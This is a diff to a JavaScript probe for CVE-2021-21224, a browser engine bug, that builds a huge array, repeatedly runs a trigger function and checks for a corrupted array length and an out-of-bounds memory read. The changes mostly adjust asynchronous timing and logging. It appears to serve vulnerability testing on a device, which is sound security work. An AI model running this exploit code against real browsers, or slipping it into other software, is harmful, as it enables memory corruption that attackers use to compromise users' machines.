@@ -1,7 +1,9 @@
-
+// CVE-2021-21224 trigger probe. Everything built asynchronously: the device aborts a
+// launch if the page blocks too long, and the setup alone allocates ~64M doubles.
 var print = (typeof print === 'function') ? print : console.log;
 if (typeof console === 'undefined') { var console = { log: function(){} }; }
 window.onerror = function (m) { print('p21224 ERR ' + m); return false; };
+print('p21224 loaded');
 var buf = new ArrayBuffer(8);
 var f64_buf = new Float64Array(buf);
 var u64_buf = new Uint32Array(buf);
@@ -54,16 +56,20 @@ corrupted_array = trigger(giant_array)[1];
 
 var search_space = [[(0x8040000-8)/8, 0x805b000/8], [(0x805b000)/8, (0x83c1000/8)-1], [0x8400000/8, (0x8701000/8)-1], [0x8740000/8, (0x8ac1000/8)-1], [0x8b00000/8, (0x9101000/8)-1]];
 
-var total = 0;
+var total = 0, built = false;
+function build() {
+  try { giant_array = Array.prototype.concat.apply([], args); giant_array.splice(giant_array.length, 0, 3.3, 3.3, 3.3); }
+  catch (e) { print('p21224 build-threw ' + e.name); return; }
+  built = true; print('p21224 built len=' + giant_array.length); setTimeout(chunk, 200);
+}
 function chunk() {
-  var end = total + 3000;
+  var end = total + 2000;
   try { for (; total < end && total < 30000; ++total) trigger(giant_array); } catch (e) { print('p21224 loop-threw ' + e.name); }
-  if (total < 30000) { if (total % 9000 === 0) print('p21224 progress ' + total); setTimeout(chunk, 0); return; }
+  if (total < 30000) { if (total % 8000 === 0) print('p21224 progress ' + total); setTimeout(chunk, 0); return; }
   var pair; try { pair = trigger(giant_array); } catch (e) { print('p21224 final-threw ' + e.name); return; }
   var len = pair[0].length, oob = "no";
   try { var v = pair[0][0x100000 / 8 + 9]; if (typeof v === 'number') oob = "yes"; } catch (e) { oob = "throw:" + e.name; }
-  print('p21224 giant=' + giant_array.length + ' corrupt_len=' + len + ' oob=' + oob);
+  print('p21224 corrupt_len=' + len + ' oob=' + oob);
   print('p21224 RESULT ' + (len !== 2 ? 'LEN-CORRUPT' : 'no-corrupt'));
 }
-print('p21224 loaded, starting async');
-setTimeout(chunk, 1200);
+setTimeout(build, 1500);
